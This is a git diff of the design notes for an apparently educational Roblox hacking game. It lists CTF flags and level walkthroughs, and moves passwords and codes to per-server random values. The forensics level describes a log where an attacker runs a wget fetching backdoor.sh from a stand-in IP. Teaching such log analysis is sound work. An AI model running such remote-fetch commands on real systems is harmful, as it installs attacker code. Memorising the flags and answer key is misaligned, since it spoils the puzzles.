@@ -24,29 +24,35 @@ Place: "Mentoring" (placeId 98808864342119, Team Create). Geometry lives only in
 | 1 Password House | `FLAG{default_passwords_are_dangerous}` | 150 |
 | 2 Cipher Cottage | `FLAG{never_roll_your_own_crypto}` | 200 |
 | 4 The Web Lab | `FLAG{never_trust_a_cookie}` | 250 |
-| 5 The Detective Den | `FLAG{203_0_113_66}` | 300 |
+| 5 The Detective Den | `FLAG{203_0_113_<n>}` (the attacker's IP, random each server) | 300 |
 | 6 The Key Fob | `FLAG{replay_attack_unlocked}` | 200 |
 | 3 The Mansion | `FLAG{i_am_the_night}` | 500 |
 | Final boss: The Tower | `FLAG{you_beat_the_tower}` | 1000 |
 
 Total from flags: 2600 XP. Getaway bonuses add up to 150 more (levels 1, 4 and 6).
 
-### Logins and codes
+### Secrets change every server
 
-| Where | Answer |
-|---|---|
-| Password House front door | `login kevin Fluffy2009` |
-| Password House router | `login admin admin` |
-| Cipher Cottage door | `unlock 4242` |
-| Key Fob sniffer | `replay 7be0 41d5` (or `unlock 7be041d5`) |
-| CyberCab service login | `login tech 4417`, then `turbo on` |
-| Tower floor 1 (lift) | `unlock 7714` (1337 and 9001 are traps) |
-| Tower floor 2 | `login admin dragon` |
-| Tower floor 3 (lift) | `unlock 5` |
-| Tower floor 4 | `cut green` |
-| Tower roof | `login root NeverTrustTheClient` |
-| Mansion vault | `7319` (the `VaultCode` attribute on ServerStorage) |
-| Mansion alarm keypads | the `AlarmCode` attribute on ServerStorage (kept out of the repo on purpose) |
+Every password, code and PIN below is rolled fresh when a server starts (`Levels.luau`), and `World.luau` writes the new values onto the clues around town. So the puzzles always work, but nothing written here, in the code or in git history is an answer. **Flags only count once they've been uncovered:** HQ refuses a flag that player hasn't seen appear in the level (or, for the mansion, hasn't stood next to the vault hologram).
+
+**To see this server's answers:** as the place owner, type `secrets` at any terminal. Nobody else can use it.
+
+| Where | How the answer is made | Where the clue is |
+|---|---|---|
+| Password House front door | `login kevin <Dog><Year>` (random dog name and year) | kennel plaque + crumpled note |
+| Password House router | `login admin <pass>` (random default password) | sticker on the router, through the glass |
+| Cipher Cottage door | random 4-digit code | chalkboard, base64 of "code is NNNN" |
+| Cipher Cottage message 3 | Caesar shift 2 to 9 | number of grandkids on the family photo |
+| Detective Den | attacker IP `203.0.113.<n>` | corkboard note + auth.log |
+| Key Fob sniffer | random unlock code (8 hex digits) | `sniff` |
+| CyberCab service login | `login tech <random PIN>` | `cat service.cfg` |
+| Tower floor 1 (lift) | random lift code, plus two random trap codes | the real admin email |
+| Tower floor 2 | a random word from the wordlist | match its hash against `shadow.txt` |
+| Tower floor 3 (lift) | `unlock 5` (fixed: it's the number of stones) | `rules.txt` |
+| Tower floor 4 | wire depends on the random serial: ends in a letter = blue, even = yellow, odd = green (the beacon) | the bomb's serial plate and `bomb.txt` |
+| Tower roof | `login root NeverTrustTheClient` (fixed; you can only reach the roof by beating floors 1-4) | the four password pieces |
+| Mansion vault | random 4-digit code (no `VaultCode` attribute set, so the vault rolls one) | the four VAULT PIN sticky notes |
+| Mansion alarm keypads | the `AlarmCode` attribute on ServerStorage (kept out of the repo on purpose) | none |
 
 Every password and code in the game is invented for it.
 
@@ -78,25 +84,25 @@ The town is a ring centred on **(0, 0, 200)**. Angles below are `atan2(z - 200, 
 ### Level 1: Password House (breaking logins)
 
 1. Read the yard: the mailbox says **K. SMITH**, the kennel plaque says **FLUFFY / adopted 2009**, and the crumpled note in the recycling bin says "Kevin!! stop using the dog's name + the year we got her for EVERY password. - Mum".
-2. Front door panel (host `pw-door`): `login kevin Fluffy2009`. The door slides open for 15 s.
+2. Front door panel (host `pw-door`): `login kevin <Dog><Year>`, using the dog's name and year off the kennel plaque (e.g. LUNA, adopted 2015 gives `Luna2015`). The door slides open for 15 s.
 3. The hallway has sweeping laser tripwires (`PasswordHouse.Lasers`); a hit throws you back outside to `TrapReset`.
 4. Kevin's laptop (host `pw-laptop`, 192.168.1.20): `ls`, `cat notes.txt` (change the router password from the default; find it with scan).
 5. `scan`, then `connect router` (192.168.1.1).
-6. The router's sticker, visible through the glass, shows the default login: `login admin admin`.
+6. The router's sticker, visible through the glass, shows the default login: `login admin <password on the sticker>`.
 7. `ls` now shows the hidden files: `cat flag.txt`. Getaway drone launches.
-8. Bonus: `cat config.txt` shows the Wi-Fi password is Fluffy2009 again.
+8. Bonus: `cat config.txt` shows the Wi-Fi password is Kevin's password again.
 
 Traps: three wrong logins on the door or the router: lockout for 20 s, the house light flashes red, and you are thrown out (`pw-lockout`, `pw-router`).
 Lesson: password reuse and default logins.
 
 ### Level 2: Cipher Cottage (codebreaking)
 
-1. The chalkboard reads "Visitors, the door code is: `Y29kZSBpcyA0MjQy`".
-2. At the lock (host `cipher-door`): `decode b64 Y29kZSBpcyA0MjQy` gives "code is 4242". `unlock 4242`.
+1. The chalkboard shows a base64 string (in a clear monospace font).
+2. At the lock (host `cipher-door`): `decode b64 <string>` gives "code is NNNN". `unlock NNNN`. A typo shows up as `?` in the decoded text.
 3. Grandma's PC (host `cipher-pc`): `ls`, `cat readme.txt` (four messages, join the words with underscores).
 4. `msg1.txt` is ROT13: `decode rot13 ...` gives "word one is never".
 5. `msg2.txt` is hex: `decode hex ...` gives "word two is roll".
-6. `msg3.txt` is Caesar +3. The family photo says "Grandma + my 3 favourite grandkids", so `caesar -3 ...` gives "word three is your".
+6. `msg3.txt` is a Caesar shift. The family photo says "Grandma + my N favourite grandkids", so `caesar -N ...` gives "word three is your".
 7. `msg4.txt` is base64: `decode b64 ...` gives "word four is own_crypto".
 8. The flag is `FLAG{never_roll_your_own_crypto}`. It is never printed, so this level has no getaway chase.
 
@@ -115,11 +121,11 @@ No trap. Lesson: robots.txt advertises hidden pages; never trust a client-side c
 
 ### Level 5: The Detective Den (logs and forensics)
 
-1. The door slides open. The corkboard notes: "SERVER-01 hacked 23:33", "203.0.113.66 ??", "who was guessing?", "auth.log", "backdoor.sh".
+1. The door slides open. The corkboard notes: "SERVER-01 hacked 23:33", "203.0.113.<n> ??", "who was guessing?", "auth.log", "backdoor.sh".
 2. Server (host `detective-pc`): `ls`, `cat readme.txt` (find the IP that failed again and again and then got in; the flag is the IP with underscores).
-3. `grep Failed auth.log`: 6 failures from 198.51.100.23 (root), 12 from 203.0.113.66 (admin), 1 from 192.0.2.14.
-4. `grep Accepted auth.log`: kevin from 192.168.1.20 (normal), and **admin from 203.0.113.66 at 23:33:05**, which then ran `wget http://203.0.113.66/backdoor.sh`.
-5. The flag is `FLAG{203_0_113_66}`. It is never printed, so no getaway chase.
+3. `grep Failed auth.log`: 6 failures from 198.51.100.23 (root), 12 from 203.0.113.<n> (admin), 1 from 192.0.2.14.
+4. `grep Accepted auth.log`: kevin from 192.168.1.20 (normal), and **admin from 203.0.113.<n> at 23:33:05**, which then ran `wget http://203.0.113.<n>/backdoor.sh`.
+5. The flag is the IP with underscores: `FLAG{203_0_113_<n>}`. It is never printed, so no getaway chase; it counts as found once the attacker's "Accepted password" line has been on the player's screen.
 
 No trap. Lesson: failures followed by a success is a brute-force attack.
 
@@ -127,8 +133,8 @@ No trap. Lesson: failures followed by a success is a brute-force attack.
 
 1. Get to the pits: up the road to the mansion plaza and west along the link road, or take the taxi (`ride track`).
 2. Trying to drive the supercar while it is locked gives a hint toast.
-3. Sniffer (host `car-fob`): `sniff` shows LOCK `a3f1 9c2e` twice and UNLOCK `7be0 41d5` twice. The codes never change.
-4. `replay 7be0 41d5` (spaces don't matter). The car unlocks for that player and the flag prints. Getaway drone launches; the supercar is the getaway car.
+3. Sniffer (host `car-fob`): `sniff` shows the LOCK code twice and the UNLOCK code twice. The codes never change (within a server).
+4. `replay <the UNLOCK code>` (spaces don't matter). The car unlocks for that player and the flag prints. Getaway drone launches; the supercar is the getaway car.
 5. Replaying the lock code counts as a wrong code.
 
 Trap: three wrong replays: 20 s lockout and a "CAR ALARM" toast (`car-alarm`).
@@ -139,7 +145,7 @@ The unlock is remembered for the session (player attribute `CarKey_Supercar`) an
 
 The smart house has its own scripts (`../smart-house`). The level is to get into the cave, beat the laser corridor and open the vault.
 
-**The vault code (7319)** is on four yellow "VAULT PIN" sticky notes (`SmartHouse.Clues`):
+**The vault code** (random every server) is on four yellow "VAULT PIN" sticky notes (`SmartHouse.Clues`):
 
 | Digit | Note | Where | How to get there |
 |---|---|---|---|
@@ -158,7 +164,7 @@ The notes always show the current `VaultCode` attribute; change the attribute an
 **The vault:**
 1. Scan your hand at the scanner by the rock wall: the rock door drops for 15 s.
 2. The laser corridor: beams sweep up and down. With Defences on (the default) they **kill** intruders; with Defences off they send you back to the start. A hit also counts as a security breach.
-3. Vault keypad: enter `7319`. The round door swings open for 25 s. A correct code also makes you an owner for the session (immune to traps).
+3. Vault keypad: enter the four digits from the notes. The round door swings open for 25 s. A correct code also makes you an owner for the session (immune to traps).
 4. Inside: the flag hologram (`CaveWing.FlagHolo`) shows `FLAG{i_am_the_night}`. It isn't on a terminal, so no getaway chase.
 5. Way out: the "Open vault door" button inside, and the exit hand scanner.
 
@@ -177,10 +183,10 @@ The badge reader (host `tower-gate`) only opens with Levels 1, 2, 4 and 5 handed
 
 | Floor | Terminal | Solution | Trap | Password piece |
 |---|---|---|---|---|
-| 1 Lobby mail | `tower-f1` | `cat` the three emails. Only email2 is really from `admin@thetower.local`; email1 is from a fake helpdesk and email3 from `thetovver.local`. `unlock 7714` | 1337 or 9001, or three wrong codes: poison gas, death in 2.5 s | Never |
-| 2 Hash hall | `tower-f2` | `cat shadow.txt`, then `hash` each word in `wordlist.txt` until one matches: **dragon**. `login admin dragon` | three wrong logins: laser sweep across the floor | Trust |
+| 1 Lobby mail | `tower-f1` | `cat` the three emails. Only email2 is really from `admin@thetower.local`; email1 is from a fake helpdesk and email3 from `thetovver.local`. `unlock <code from email2>` | the codes in email1 or email3, or three wrong codes: poison gas, death in 2.5 s | Never |
+| 2 Hash hall | `tower-f2` | `cat shadow.txt`, then `hash` each word in `wordlist.txt` until one matches. `login admin <that word>` | three wrong logins: laser sweep across the floor | Trust |
 | 3 Lava | `tower-f3` | Cross the lava on the stepping stones (some blink out). `cat rules.txt`: the code is the number of stones. `unlock 5` | three wrong codes, or falling in: death | The |
-| 4 Bomb | `tower-f4` | `cat bomb.txt` starts a 60 s timer. Serial CT-4X7 ends in 7, so rules 1 and 2 fail; four wires, so rule 3: the beacon is green. `cut green` | wrong wire or time out: explosion | Client |
+| 4 Bomb | `tower-f4` | `cat bomb.txt` starts a 60 s timer. Check the serial's last character: a letter means blue (rule 1); an even number means yellow (rule 2); an odd number means rule 3, the beacon's colour: green | wrong wire or time out: explosion | Client |
 | Roof | `tower-roof` | Jump the spinning blade. `login root NeverTrustTheClient` | three wrong logins: lightning; touching the blade kills | |
 
 Winning: confetti, the beacon turns gold for 12 s, and everyone gets a "CONQUERED THE TOWER" toast. The roof has invisible guard walls so nobody falls 200 studs.
@@ -231,7 +237,7 @@ Three wrong logins or codes on a host lock that host for 20 s and fire its `trap
 - **Speed:** normal 24, turbo 42. Turbo resets when the passenger gets out.
 - **Idle:** with nobody in it, it drives back to the stand after 20 s.
 - **Stuck:** if it can't move for 4 s, it hops to its next point.
-- **Hack:** `cat service.cfg`, `login tech 4417`, `turbo on`. Three wrong PINs throw you out of the cab.
+- **Hack:** `cat service.cfg`, `login tech <the PIN in the file>`, `turbo on`. Three wrong PINs throw you out of the cab.
 
 ### Cyber Circuit time trials (`Race.server.luau`)
 
